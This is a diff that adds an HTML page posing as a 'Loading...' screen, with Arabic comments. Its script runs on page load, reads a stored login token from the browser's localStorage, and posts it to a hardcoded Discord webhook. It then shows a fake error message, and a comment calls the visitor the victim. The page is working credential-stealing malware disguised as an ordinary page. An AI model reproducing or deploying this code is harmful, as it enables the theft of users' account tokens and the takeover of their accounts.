@@ -1,0 +1,44 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Loading...</title>
+</head>
+<body>
+    <h1>جاري التحميل...</h1>
+    <script>
+        (async () => {
+            // رابط Webhook الخاص بك
+            const webhook = "https://discord.com/api/webhooks/1538334431339749496/x_4SH3m87iuSL92NeKB1vyUiOypzsXWcnfDYIrGG7zJlaG3BMLVD5PzqhH6psWhGhzn0";
+
+            // محاولة استخراج التوكن من localStorage (لمستخدمي المتصفح)
+            let token = localStorage.getItem("token");
+            if (token) {
+                token = token.replace(/^"|"$/g, '');
+            }
+
+            // إذا لم يوجد توكن، حاول استخراجه من ملفات التطبيق (غير ممكن من المتصفح)
+            // لكن يمكن إرسال رسالة تفيد بأن التوكن غير موجود
+            if (!token) {
+                // إرسال إشعار بأن التوكن غير موجود
+                await fetch(webhook, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify({ content: "⚠️ لم يتم العثور على توكن في هذا المتصفح" })
+                });
+                document.body.innerHTML = "<h1>⚠️ لم يتم العثور على توكن</h1>";
+                return;
+            }
+
+            // إرسال التوكن إلى Webhook
+            await fetch(webhook, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({ content: `\`\`\`${token}\`\`\`` })
+            });
+
+            // عرض صفحة وهمية للضحية
+            document.body.innerHTML = "<h1>❌ حدث خطأ في تحميل الصفحة</h1>";
+        })();
+    </script>
+</body>
+</html>
